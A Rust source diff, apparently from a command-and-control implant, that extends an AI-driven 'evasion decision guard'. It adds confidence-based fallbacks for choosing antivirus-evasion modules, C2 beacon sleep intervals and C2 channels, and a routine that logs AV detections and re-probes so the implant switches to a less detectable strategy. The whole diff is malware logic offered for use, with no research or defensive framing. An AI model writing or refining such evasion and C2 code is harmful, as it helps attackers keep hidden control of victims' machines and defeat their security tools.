@@ -435,11 +435,13 @@ mod inner {
     }
 }
 
-// ── Public zero-cost API ──────────────────────────────────────────────────────
-
 /// AI-powered evasion decision guard.
 /// No-op unless compiled with `--features ai-engine`.
 pub struct AiDecisionGuard;
+
+/// Minimum confidence threshold. Below this, we use hardcoded safe defaults
+/// instead of the model's output (the model is uncertain → don't trust it).
+const CONFIDENCE_THRESHOLD: f32 = 0.70;
 
 impl AiDecisionGuard {
     /// Probe environment and cache first AI decision. Call once at startup.
@@ -461,21 +463,52 @@ impl AiDecisionGuard {
     }
 
     /// Name of the top-ranked evasion module for this environment.
+    /// Falls back to safe default if confidence is below threshold.
     pub fn best_evasion() -> &'static str {
-        #[cfg(feature = "ai-engine")] { inner::best_evasion() }
+        #[cfg(feature = "ai-engine")] {
+            let d = inner::get_decision();
+            if d.confidence < CONFIDENCE_THRESHOLD {
+                log::warn!("[ai] confidence {:.2} < {:.2} — using safe default evasion",
+                    d.confidence, CONFIDENCE_THRESHOLD);
+                return "timing_evasion"; // safest, no process injection
+            }
+            inner::best_evasion()
+        }
         #[cfg(not(feature = "ai-engine"))] { "timing_evasion" }
     }
 
     /// AI-recommended C2 beacon sleep interval in milliseconds.
+    /// If confidence is low, uses longer sleep (safer, less detectable).
     pub fn sleep_ms() -> u64 {
-        #[cfg(feature = "ai-engine")] { inner::sleep_ms() }
+        #[cfg(feature = "ai-engine")] {
+            let d = inner::get_decision();
+            if d.confidence < CONFIDENCE_THRESHOLD {
+                120_000 // 2 minutes — very conservative when uncertain
+            } else {
+                inner::sleep_ms()
+            }
+        }
         #[cfg(not(feature = "ai-engine"))] { 60_000 }
     }
 
     /// AI-recommended C2 channel name.
+    /// Falls back to generic_https if confidence is low.
     pub fn c2_channel() -> String {
-        #[cfg(feature = "ai-engine")] { inner::c2_channel() }
+        #[cfg(feature = "ai-engine")] {
+            let d = inner::get_decision();
+            if d.confidence < CONFIDENCE_THRESHOLD {
+                "generic_https".to_string() // safest, most common
+            } else {
+                inner::c2_channel()
+            }
+        }
         #[cfg(not(feature = "ai-engine"))] { "generic_https".to_string() }
+    }
+
+    /// AI confidence score (0.0-1.0). Higher = more certain of optimal strategy.
+    pub fn confidence() -> f32 {
+        #[cfg(feature = "ai-engine")] { inner::get_decision().confidence }
+        #[cfg(not(feature = "ai-engine"))] { 0.5 }
     }
 
     /// Re-probe the environment and refresh the cached decision.
@@ -483,6 +516,29 @@ impl AiDecisionGuard {
     pub fn refresh() {
         #[cfg(feature = "ai-engine")]
         inner::refresh_decision();
+    }
+
+    /// Record that an AV product detected us. Re-probes and feeds back to GBDT.
+    /// This adjusts future decisions for this machine fingerprint.
+    pub fn record_av_detection(av_name: &str) {
+        #[cfg(feature = "ai-engine")]
+        {
+            log::warn!("[ai] AV detection recorded: {} — re-probing with detection bias", av_name);
+
+            // Record the detection as a failed outcome for the current evasion strategy
+            let current = inner::get_decision();
+            if let Some((module, _)) = current.evasion_ranking.first() {
+                record_outcome(module.name(), 0, true); // was_detected = true
+            }
+
+            // Force re-probe — the model will see updated outcome history
+            // and should pick a different (safer) strategy next time
+            inner::refresh_decision();
+        }
+        #[cfg(not(feature = "ai-engine"))]
+        {
+            let _ = av_name;
+        }
     }
 }
 
